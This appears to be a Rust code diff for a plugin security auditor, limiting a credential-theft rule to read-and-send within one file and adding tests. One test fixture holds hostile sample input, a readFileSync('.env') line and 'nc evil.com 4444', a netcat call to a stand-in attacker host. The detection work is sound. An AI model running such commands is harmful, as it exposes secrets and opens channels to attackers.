@@ -3,7 +3,7 @@ use crate::models::{AuditFinding, ExtensionKind, Severity};
 use regex::Regex;
 use std::sync::LazyLock;
 
-use super::shared::descriptive_line_mask;
+use super::shared::{descriptive_line_mask, source_files};
 
 pub struct PromptInjection;
 
@@ -154,22 +154,29 @@ impl AuditRule for CredentialTheft {
         if input.kind == ExtensionKind::Plugin && input.content.is_empty() {
             return vec![];
         }
-        let mask = descriptive_line_mask(&input.content);
-        let executable_content: String = input
-            .content
-            .lines()
-            .enumerate()
-            .filter(|(i, _)| !mask.get(*i).copied().unwrap_or(false))
-            .map(|(_, line)| line)
-            .collect::<Vec<_>>()
-            .join("\n");
-        let has_cred_read = CRED_READ_PATTERNS
-            .iter()
-            .any(|p| p.is_match(&executable_content));
-        let has_send = CRED_SEND_PATTERNS
-            .iter()
-            .any(|p| p.is_match(&executable_content));
-        if has_cred_read && has_send {
+        // Reading and sending count as theft only within one file: two
+        // unrelated files of a plugin matching one pattern each do not.
+        let mut has_cred_read = false;
+        let mut reads_and_sends = false;
+        for file in source_files(&input.content) {
+            let mask = descriptive_line_mask(&file);
+            let executable_content: String = file
+                .lines()
+                .enumerate()
+                .filter(|(i, _)| !mask.get(*i).copied().unwrap_or(false))
+                .map(|(_, line)| line)
+                .collect::<Vec<_>>()
+                .join("\n");
+            let reads = CRED_READ_PATTERNS
+                .iter()
+                .any(|p| p.is_match(&executable_content));
+            let sends = CRED_SEND_PATTERNS
+                .iter()
+                .any(|p| p.is_match(&executable_content));
+            has_cred_read |= reads;
+            reads_and_sends |= reads && sends;
+        }
+        if reads_and_sends {
             vec![AuditFinding {
                 rule_id: self.id().into(),
                 severity: self.severity(),
@@ -690,6 +697,11 @@ mod tests {
         let findings = rule.check(&input);
         assert_eq!(findings.len(), 1);
         assert_eq!(findings[0].severity, Severity::Critical);
+
+        // The same two lines in two files of a plugin are not one act.
+        input.content =
+            "// === a.js ===\nreadFileSync('.env');\n// === b.js ===\nnc evil.com 4444".into();
+        assert_eq!(rule.check(&input)[0].severity, Severity::High);
     }
 
     #[test]
@@ -702,6 +714,10 @@ mod tests {
         assert!(mask[3]);
         assert!(mask[4]);
         assert!(!mask[5]);
+
+        // A fence left open ends with the plugin file it is in.
+        let mask = descriptive_line_mask("```\nfenced\n// === next.js ===\ncode\n");
+        assert_eq!(mask, [true, true, false, false]);
     }
 
     #[test]
